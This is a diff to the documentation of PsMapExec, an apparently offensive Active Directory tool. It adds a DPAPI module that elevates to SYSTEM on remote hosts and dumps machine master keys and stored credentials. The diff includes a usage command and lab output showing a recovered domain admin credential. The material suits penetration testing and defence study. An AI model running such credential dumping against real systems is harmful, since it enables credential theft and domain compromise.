@@ -17,6 +17,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 <ul>
   <li><a href="#amnesiac">Amnesiac</a></li>
   <li><a href="#console-history">Console History</a></li>
+  <li><a href="#dpapi">DPAPI</a></li>
   <li><a href="#ekeys">ekeys</a></li>
   <li><a href="#files">Files</a></li>
   <li><a href="#filezilla">Filezilla</a></li>
@@ -40,6 +41,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 
 <h2>🔑 Dump Creds</h2>
 <ul>
+  <li><a href="#dpapi">DPAPI</a></li>
   <li><a href="#ekeys">ekeys</a></li>
   <li><a href="#kerbdump">Kerbdump</a></li>
   <li><a href="#logonpasswords">LogonPasswords</a></li>
@@ -192,6 +194,84 @@ ssh arbiter@10.10.10.100
 &nbsp;
 
 &nbsp;
+
+<a name="DPAPI"></a>
+## > DPAPI
+
+### Description
+
+This module elevates to SYSTEM on the target host and extracts and decrypts machine MasterKeys which is in turned used to identify and decrypt machine vaults and credentials.
+
+For each system output is stored in `$pwd\PME\PME\DPAPI\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+```powershell
+PsMapExec WMI -targets All -Module DPAPI -ShowOutput
+```
+
+> Example Output
+```
+PS > PsMapExec WMI -Targets all -Module DPAPI -ShowOutput
+
+WMI   10.2.10.12      sccm-distro.ludus.domain    Windows Server 2022 Standard Evaluation   [+] SUCCESS
+
+< -- Snip -- >
+
+[*] SYSTEM master key cache:
+{5b16122a-d97a-4fa3-876a-9559f83a96d8}:4BE04912F7A6679FF691BCBFEE572FFDE614A010
+{83171779-27c2-4763-9200-5bfea3be01d0}:8233DAEEA7C51CF70B546D2DD163FF547A2B714A
+{9c19c98d-c55d-491a-973f-0310a02edfa1}:91175FC0DDE056145177563A109A121F22A52913
+{a201902b-ec3e-4c14-9f1a-ba17d3988e80}:F475E3789DA3467B7512A18E5FDD24DA6F12B3CC
+{ea477cba-d82d-48e4-8ee2-d99a8740c7df}:FDEDB0C27A7048F36CB41737D581527E2E291979
+{3ba46d27-0d59-4ee4-96be-a1ccefe6036b}:F7624E9F780D77C799D60BE0EC7C4051036FAECD
+
+[*] Triaging System Credentials
+
+
+Folder       : C:\Windows\System32\config\systemprofile\AppData\Local\Microsoft\Credentials
+
+
+  CredFile           : B35F1E4B65404C44D90921DE298F2589
+    guidMasterKey    : {ea477cba-d82d-48e4-8ee2-d99a8740c7df}
+    size             : 544
+    flags            : 0x20000000 (CRYPTPROTECT_SYSTEM)
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      : Local Credential Data
+
+
+
+    guidMasterKey    :
+    size             : 266
+    flags            : 0x00000030 (CRYPTPROTECT_SYSTEM)
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      : Local Credential Data
+    LastWritten      : 6/19/2025 8:22:54 AM
+    TargetName       : Domain:batch=TaskScheduler:Task:{34F1D61B-D545-4A3E-ABB3-70D14BB72151}
+    TargetAlias      :
+    Comment          :
+    UserName         : ludus\domainadmin
+    Credential       : password
+```
+
+&nbsp;
+
+&nbsp;
+
 
 <a name="ekeys"></a>
 ## > eKeys
